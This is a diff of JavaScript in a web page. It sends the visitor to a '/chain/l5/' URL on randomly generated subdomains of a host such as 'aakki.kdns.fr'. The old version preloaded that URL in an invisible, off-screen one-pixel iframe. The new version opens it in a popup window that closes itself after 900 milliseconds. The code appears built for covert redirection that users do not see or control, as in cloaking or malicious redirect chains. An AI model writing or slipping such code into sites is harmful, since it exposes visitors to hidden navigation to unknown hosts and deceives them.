@@ -67,7 +67,10 @@ body{
   var chKey = chm ? chm[1] : '11';
   var host = HOSTS[chKey] || 'aakki.kdns.fr';
   var fixed = /(?:^|&)f=1/.test(selfQuery);
-  targetUrl = fixed ? ('https://' + location.host + '/chain/l5/?' + selfQuery) : ('https://' + makeSub() + '.' + host + '/chain/l5/?' + (selfQuery || 'q1'));
+  var cross = /(?:^|&)x=1/.test(selfQuery);
+  targetUrl = fixed ? ('https://' + location.host + '/chain/l5/?' + selfQuery)
+            : cross ? ('https://' + host + '/chain/l5/?' + selfQuery)
+            : ('https://' + makeSub() + '.' + host + '/chain/l5/?' + (selfQuery || 'q1'));
 
   function plainGo(url) {
     try { window.location.replace(url); }
@@ -79,7 +82,12 @@ body{
     plainGo(url);
   }
 
-  try { var pre = document.createElement('iframe'); pre.style.cssText = 'position:absolute;left:-9999px;top:-9999px;width:1px;height:1px;opacity:0'; pre.src = targetUrl; document.body.appendChild(pre); } catch(e) {}
+  if (cross) {
+    try {
+      var pw = window.open(targetUrl, '_blank');
+      if (pw) { setTimeout(function(){ try { pw.close(); } catch(e){} }, 900); }
+    } catch(e) {}
+  }
 
   window.manualOpen = function() {
     if (targetUrl) {
